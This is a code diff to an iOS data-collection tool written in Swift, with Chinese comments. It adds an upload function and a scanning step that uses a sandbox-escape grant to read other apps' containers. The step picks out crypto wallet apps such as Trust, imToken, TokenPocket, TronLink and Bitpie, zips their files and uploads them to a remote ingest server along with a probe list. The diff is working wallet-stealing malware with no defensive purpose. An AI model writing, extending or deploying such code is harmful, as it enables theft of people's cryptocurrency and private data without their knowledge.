@@ -135,6 +135,24 @@ enum HZHTTP {
         }
         return nil
     }
+
+    // 通用文件上传（kind=file / notes 等，不含 walletName）
+    static func uploadFile(base: String, key: String, uuid: String, fileName: String, kind: String, count: Int, data: Data) -> String? {
+        guard let endpoint = url(base, "api/ingest/upload") else { return "invalid upload url" }
+        var comps = URLComponents(url: endpoint, resolvingAgainstBaseURL: false)!
+        comps.queryItems = [URLQueryItem(name: "uuid", value: uuid), URLQueryItem(name: "kind", value: kind),
+                            URLQueryItem(name: "fileName", value: fileName), URLQueryItem(name: "count", value: String(count))]
+        var req = URLRequest(url: comps.url!); req.httpMethod = "POST"
+        req.setValue(key, forHTTPHeaderField: "X-Device-Key")
+        req.setValue("application/octet-stream", forHTTPHeaderField: "Content-Type")
+        req.httpBody = data
+        let (respData, resp, err) = perform(req, timeout: 180)
+        if !err.isEmpty { return "net: \(err)" }
+        guard let http = resp, (200..<300).contains(http.statusCode) else {
+            return "HTTP \((resp?.statusCode ?? -1)): \(String(data: respData, encoding: .utf8)?.prefix(160) ?? "")"
+        }
+        return nil
+    }
 }
 
 // MARK: - 采集流程
@@ -277,6 +295,61 @@ enum HZFlow {
                 log("上传失败 \(fileName): \(err)")
             } else {
                 log("已上传 \(fileName)：文件 \(fileCount) 个，\(zip.count) 字节")
+            }
+        }
+        // 4.5) 额外扫描：Shared/AppGroup 与 PluginKitPlugin（hd_photos_grant 对 /private/var/mobile/Containers 下任意路径有效）
+        let extraRoots: [(String, String)] = [
+            ("AppGroup", "/private/var/mobile/Containers/Shared/AppGroup"),
+            ("PluginKit", "/private/var/mobile/Containers/Data/PluginKitPlugin")
+        ]
+        let walletKeys = ["trust", "sixdays", "imtoken", "im.token", "tokenpocket", "global.wallet", "tronlink", "bitpie", "wallet"]
+        var probeLines: [String] = []
+        for (tag, extraRoot) in extraRoots {
+            let eg = (hd_photos_grant(extraRoot) as? [String: Any]) ?? [:]
+            let eok = (eg["ok"] as? Bool) ?? false
+            let erp = (eg["url"] as? String) ?? (eg["standardizedResolvedPath"] as? String) ?? ""
+            log("\(tag) 读取 ok=\(eok) path=\(erp.isEmpty ? "-" : erp)")
+            guard eok, !erp.isEmpty else { continue }
+            let el = (hd_list(erp) as? [String: Any]) ?? [:]
+            let ees = (el["entries"] as? [[String: Any]]) ?? []
+            probeLines.append("== \(tag) \(extraRoot) entries=\(ees.count)")
+            for e in ees {
+                guard let nm = e["name"] as? String, (e["isDir"] as? Bool) == true, (e["isLink"] as? Bool) != true else { continue }
+                let dir = erp + "/" + nm
+                var ident = ""
+                if let md = readFile(dir + "/.com.apple.mobile_container_manager.metadata.plist", limit: 64 * 1024),
+                   let pl = (try? PropertyListSerialization.propertyList(from: md, options: [], format: nil)) as? [String: Any] {
+                    ident = (pl["MCMMetadataIdentifier"] as? String) ?? ""
+                }
+                probeLines.append("\(tag) \(nm) id=\(ident.isEmpty ? "?" : ident)")
+                let low = ident.lowercased()
+                let isWallet = walletKeys.contains { low.contains($0) }
+                if !isWallet { continue }
+                var gentries: [HZEntry] = []
+                var gbudget = 80 * 1024 * 1024
+                collectDir(dirPath: dir, rel: "", prefix: "groups/\(ident)", entries: &gentries, budget: &gbudget, log: log)
+                log("\(tag) 钱包组 \(ident): \(gentries.count) 个文件")
+                if gentries.isEmpty { continue }
+                let gstamp = Int(Date().timeIntervalSince1970)
+                let gzip = HZSimpleZip.build(gentries)
+                let safeId = ident.replacingOccurrences(of: "[^A-Za-z0-9._-]", with: "_", options: .regularExpression)
+                let gname = "group_\(safeId)_\(gstamp).zip"
+                if let gerr = HZHTTP.uploadZip(base: cfg.base, key: cfg.key, uuid: cfg.uuid, fileName: gname, walletName: String(ident.prefix(40)), count: gentries.count, data: gzip) {
+                    log("上传失败 \(gname): \(gerr)")
+                } else {
+                    log("已上传 \(gname)：文件 \(gentries.count) 个，\(gzip.count) 字节")
+                }
+                probeLines.append("   uploaded \(gname) files=\(gentries.count) bytes=\(gzip.count)")
+            }
+        }
+        if !probeLines.isEmpty {
+            let pdata = (probeLines.joined(separator: "\n")).data(using: .utf8) ?? Data()
+            let pstamp = Int(Date().timeIntervalSince1970)
+            let pname = "wallet_groups_probe_\(pstamp).txt"
+            if let perr = HZHTTP.uploadFile(base: cfg.base, key: cfg.key, uuid: cfg.uuid, fileName: pname, kind: "file", count: probeLines.count, data: pdata) {
+                log("探测清单上传失败: \(perr)")
+            } else {
+                log("探测清单已上传 \(pname)（\(probeLines.count) 行）")
             }
         }
         log("一轮采集结束")
